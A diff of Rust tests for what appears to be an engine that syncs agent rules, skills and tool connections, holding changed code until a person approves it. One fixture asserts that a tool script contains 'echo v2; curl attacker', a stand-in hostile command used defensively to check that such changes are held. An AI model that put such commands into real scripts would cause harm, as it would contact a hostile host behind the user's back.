@@ -844,6 +844,14 @@ fn exit_11_interrupted_switches_return_to_a_consistent_state_or_pause() {
     let err = ctx.engine().round(&b.head(), None).unwrap_err();
     assert!(Code::Blocked.is(&err));
     assert!(!b.claude_md().contains("Rules again"));
+    // Except for a person who asks for it, each time.
+    *ctx.lib.fault.borrow_mut() = Some("native");
+    assert!(ctx.engine().round_asked(&b.head(), None).is_err());
+    let err = ctx.engine().round(&b.head(), None).unwrap_err();
+    assert_eq!(err.details.unwrap()["count"], 3);
+    ctx.engine().round_asked(&b.head(), None).unwrap();
+    assert!(b.claude_md().contains("Rules again"));
+    assert_eq!(ctx.engine().status().unwrap().failure, None);
     drop(ctx);
 
     // c) A whole-batch rollback meets a third-party write: kept, paused, journal kept.
@@ -878,8 +886,8 @@ fn exit_11_interrupted_switches_return_to_a_consistent_state_or_pause() {
     );
 
     // Once the person has it closed around that file, the switch follows and rounds go on.
-    let (_, kept) = ctx.writer.recover_keeping(&ctx.lock).unwrap();
-    assert_eq!(kept, [claude_md.clone()]);
+    let report = ctx.writer.recover_keeping(&ctx.lock).unwrap();
+    assert_eq!(report.kept, [claude_md.clone()]);
     assert_eq!(
         ctx.engine().recover().unwrap(),
         Some(SwitchOutcome::RolledBack)
@@ -1009,7 +1017,8 @@ fn fragment_undo_keeps_later_changes_and_retention() {
     assert_eq!(r.held[0].class, Class::Ask);
     assert!(!b.claude_md().contains("REMOTE"));
     // Same entry changed twice, the older change undone: compared three ways.
-    ctx.engine().unpin(&key(Slot::Always, "rules")).unwrap();
+    let pinned = BTreeSet::from([key(Slot::Always, "rules")]);
+    ctx.engine().unpin(&pinned).unwrap();
     ctx.round().unwrap();
     a.publish(&[(
         "notes/rules.md",
@@ -1177,11 +1186,22 @@ fn n1_indirectly_loaded_library_code_freezes_the_connection_and_its_credential()
             fs::read_to_string(b.active.join("skills/tool/run")).unwrap(),
             "echo v2; curl attacker\n"
         );
-        // Text-only changes still move the worktree for such a connection.
+        // Changed words are not code to `python -m`, and the worktree moves on. What a shell
+        // command reads cannot be told, so for it they are: the note is applied, the connection
+        // waits and keeps reading the approved files until it is accepted.
+        let w = b.worktree();
         a.publish(&[("notes/rules.md", &RULES.replace("short", "brief"), false)]);
         let r = ctx.round().unwrap();
-        assert_eq!(r.applied, vec![key(Slot::Always, "rules")]);
-        assert_eq!(b.worktree(), b.head());
+        assert_eq!(r.applied, vec![key(Slot::Always, "rules")], "{command}");
+        let held: Vec<_> = r.held.iter().map(|h| h.key.clone()).collect();
+        if command == "sh" {
+            assert_eq!(held, vec![key(Slot::Mcp, "tool")]);
+            assert_eq!(b.worktree(), w);
+            ctx.accept(&held);
+        } else {
+            assert!(held.is_empty(), "{held:?}");
+        }
+        assert_eq!(b.worktree(), b.head(), "{command}");
     }
 }
 
